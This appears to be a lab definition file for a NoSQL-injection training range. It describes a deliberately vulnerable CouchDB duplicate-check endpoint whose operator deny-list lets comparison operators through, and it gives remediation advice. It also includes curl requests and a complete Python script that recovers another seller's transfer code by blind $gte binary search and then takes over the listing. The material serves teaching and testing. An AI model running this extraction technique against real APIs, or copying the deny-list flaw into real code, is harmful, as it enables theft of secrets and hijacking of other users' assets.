@@ -1,0 +1,140 @@
+# REST-VH-04: Transfer code, one comparison at a time. Lab data for the NoSQLi Range academy.
+id: REST-VH-04
+order: 51
+title: Transfer code, one comparison at a time
+category: rest-api
+technique: blind
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Very Hard
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-204
+  - CWE-639
+summary: 'The Seller Hub duplicate check puts a JSON match object into a CouchDB Mango selector. Top-level operators and pattern operators
+  are refused, but field names and comparisons go through, and the answer is one bit: exists.'
+scenario: Sellers can take over another seller's listing with its SKU and its 12-character transfer code (POST /api/v2/seller/listings/transfer);
+  your own listings show their codes. Before listing a product, the Seller Hub checks for duplicates with POST /api/v2/seller/listings/exists.
+  You are Copperleaf Home (S-1043). Northwind Pottery (S-1187) has a consignment listing, NWP-CON-01.
+objective: Take over Northwind Pottery's consignment listing NWP-CON-01 with its exact transfer code.
+application:
+  feature: Seller Hub duplicate check and listing transfers (app API v2, CouchDB)
+  route: POST /api/v2/seller/listings/exists
+  vulnerable_parameter: 'match (JSON object: field names and comparison operators)'
+  other_parameters: []
+  query_context: 'Fields of match spread into the Mango selector of POST /<db>/_find, next to type: listing'
+  start: /developers
+query:
+  vulnerable: 'POST /nm2_sellerhub_restvh04/_find {"selector": {"sku": "NWP-CON-01", "transfer_code": {"$gte": "M"}, "type": "listing"},
+    "fields": ["_id"], "limit": 1}'
+  secure: 'POST /nm2_sellerhub_restvh04/_find {"selector": {"type": "listing", "sku": {"$eq": "NWP-CON-01"}}, "fields": ["_id"], "limit":
+    1}'
+learning_objectives:
+- Find which fields and operators a partial filter still lets through.
+- Extract a value with ordered comparisons ($gte) when pattern operators are blocked.
+- Know CouchDB's collation order for the characters you extract.
+prerequisites:
+- CDB-01 and BLIND-01 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: seller@copperleaf.example
+  password: Copperleaf-2026
+  role: Seller S-1043 Copperleaf Home (you)
+completion:
+  rule: target_documents_returned
+  condition: The transfer API accepted the exact transfer code of Northwind Pottery's consignment listing.
+  evidence: The shop reports the listing a transfer was requested for; the validator compares it with Northwind Pottery's consignment
+    listing.
+reset:
+  procedure: Deletes and recreates the partitioned CouchDB database nm2_sellerhub_restvh04 with new transfer codes and a new member
+    password, and rebuilds nm2_lab_restvh04. Your progress is kept.
+  scope:
+  - mongodb
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-VH-04 secure, listingExists)
+  summary: 'The duplicate check takes one SKU, a string of the documented shape compared with $eq: no field name or operator from the
+    request reaches the selector.'
+code:
+  region: NM2:REST-VH-04
+  vulnerable: services/shop/src/vulnerable/restvh04-listing-exists.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Source: match in the JSON body of POST /api/v2/seller/listings/exists.'
+- 'Filter: at most four keys, none starting with $, and no $regex or $beginsWith anywhere.'
+- 'Sink: couch.post(''/<db>/_find'', { selector: { ...match, type: ''listing'' }, limit: 1 }).'
+- 'Observed: exists true or false; then the transfer with the recovered code.'
+root_cause: 'A deny-list of operators on a client-built selector: the selector''s shape belongs to the client, so any field and any
+  operator not on the list is a question about the data.'
+remediation:
+- 'Build the selector on the server from typed values: the SKU with $eq, nothing else.'
+- Keep secrets such as transfer codes out of the documents general queries can reach, or hash them.
+- Rate-limit the duplicate check.
+hints:
+- Your own listings carry a field the duplicate check could also be asked about.
+- $regex and $beginsWith are refused. Comparison operators are not.
+- 'transfer_code >= prefix + c is true for every c up to the real character: binary-search each of the 12 positions.'
+solution:
+  walkthrough:
+  - text: 'Sign in as the seller in the browser where you launched the lab. Copy the Cookie header of any NexaMart2 request in the browser
+      where you launched the lab into $C (it binds your requests to this lab instance). List your own listings: each shows transfer_code.'
+    code: 'curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/seller/listings'
+  - text: 'Ask the duplicate check about another seller''s listing. Patterns are refused, comparisons are not:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"match":{"sku":"NWP-CON-01","transfer_code":{"$regex":"^A"}}}' http://127.0.0.1:8680/api/v2/seller/listings/exists
+      {"error":"Pattern searches are disabled on this endpoint."}
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"match":{"sku":"NWP-CON-01","transfer_code":{"$gte":"M"}}}' http://127.0.0.1:8680/api/v2/seller/listings/exists
+  - text: 'With 32 possible characters, five questions settle one, so the 12-character code takes 60. The transfer answers 202 and the
+      lab is solved; in the secure build match takes only {"sku": …}. The complete solution script:'
+    code: |-
+      # REST-VH-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+
+      def sign_in(email, password):
+          page = s.get(SHOP + "/account/login").text
+          csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+          r = s.post(SHOP + "/account/login", data={"email": email, "password": password, "_csrf": csrf})
+          if "Sign out" not in r.text:
+              sys.exit("sign-in failed")
+
+
+      sign_in("seller@copperleaf.example", "Copperleaf-2026")
+      print(s.get(SHOP + "/api/v2/seller/listings").json()["listings"][0])  # your own listings show transfer_code
+      SKU = "NWP-CON-01"  # Northwind Pottery's consignment listing
+
+
+      def exists(match):
+          r = s.post(SHOP + "/api/v2/seller/listings/exists", json={"match": match})
+          return r.status_code == 200 and r.json()["exists"] is True
+
+
+      if not exists({"sku": SKU, "transfer_code": {"$gte": ""}}):
+          sys.exit("the duplicate check does not take a comparison")
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # CouchDB collation puts digits before letters too
+      code = ""
+      for _ in range(12):  # the largest character c with transfer_code >= code + c, five questions each
+          lo, hi = 0, len(A) - 1
+          while lo < hi:
+              mid = (lo + hi + 1) // 2
+              lo, hi = (mid, hi) if exists({"sku": SKU, "transfer_code": {"$gte": code + A[mid]}}) else (lo, mid - 1)
+          code += A[lo]
+      if not exists({"sku": SKU, "transfer_code": code}):
+          sys.exit("the code was not confirmed")
+      r = s.post(SHOP + "/api/v2/seller/listings/transfer", json={"sku": SKU, "transferCode": code})
+      print(code, r.status_code, r.text)
+      if r.status_code != 202:
+          sys.exit(1)
+database_notes: Mango compares strings with ICU collation. For upper-case letters and digits that is digits first, then A to Z, the
+  same order as Python's sorted(); a shorter prefix sorts before every string that starts with it.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-VH-04-vulnerable]
